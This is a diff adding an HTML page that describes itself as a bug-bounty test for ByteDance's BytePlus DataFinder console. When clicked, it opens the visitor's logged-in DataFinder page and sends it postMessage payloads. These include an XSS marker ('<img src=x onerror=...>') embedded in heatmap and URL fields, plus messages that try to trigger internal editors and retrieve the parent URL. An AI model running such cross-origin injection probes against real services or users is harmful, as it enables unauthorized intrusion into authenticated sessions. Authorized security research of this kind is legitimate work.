@@ -1,0 +1,34 @@
+<!doctype html><html><head>
+<meta name="robots" content="noindex, nofollow"><meta charset="utf-8"><title>probe 22068: message listeners on console.byteplus.com/datafinder</title></head>
+<body style="font:14px system-ui;margin:16px">
+<p>Security test page for the ByteDance bug bounty program. Opens the DataFinder page of the person who clicks and sends marker messages to its message listeners. Replies are shown here only and are sent nowhere.</p>
+<button id="go" style="font:16px system-ui;padding:8px 14px">open target</button>
+<button id="probe" style="font:16px system-ui;padding:8px 14px">send markers</button>
+<button id="heat" style="font:16px system-ui;padding:8px 14px">send openHeatMapCore</button>
+<pre id="log" style="background:#f4f4f4;padding:8px;white-space:pre-wrap"></pre>
+<script>
+(function(){
+  var O='https://console.byteplus.com', PAGE=O+'/datafinder/project/2428400/event-analysis', T0=Date.now(), lines=[], w=null;
+  function L(s){lines.push(((Date.now()-T0)/1000).toFixed(2)+'s '+s);document.getElementById('log').textContent=lines.join('\n');}
+  function post(o){try{w.postMessage(o,O);L('SENT '+JSON.stringify(o));}catch(e){L('send fail '+e);}}
+  addEventListener('message',function(e){if(!w||e.source!==w)return;var s;try{s=JSON.stringify(e.data)}catch(x){s=String(e.data)}L('RECV '+e.origin+' '+String(s).slice(0,400));});
+  document.getElementById('go').onclick=function(){w=open(PAGE,'zq22068');L(w?'opened '+PAGE:'popup blocked');};
+  document.getElementById('probe').onclick=function(){
+    if(!w){L('no target');return;}
+    var M='<img src=x onerror="window.__zq22068=1">';
+    [
+      {type:'init',data:{token:'BYTEFINDER'},frameId:'zq1'},
+      {type:'tea:openVisualABEditor',appId:-1,lang:'zh_CN'},
+      {type:'tea:openVisualEditor',lang:'zh_CN'},
+      {type:'tea:openTesterEventInspector',lang:'zh_CN'},
+      {type:'tea:openHeatMapCore',app_id:-1},
+      {type:'[heatmap-sdk]returnData',data:[{btm_code:'zq',block_name:M,show_data:[{label:M,value:M}]}]},
+      {type:'URL_CHANGE',data:{resultId:M}},
+      {eventName:'getParentUrl'},
+      {eventName:'oncallSiteRegion'}
+    ].forEach(function(o,i){setTimeout(function(){post(o)},i*400);});
+  };
+  document.getElementById('heat').onclick=function(){if(w)post({type:'tea:openHeatMapCore',app_id:15001});};
+  L('ready '+location.origin);
+})();
+</script></body></html>
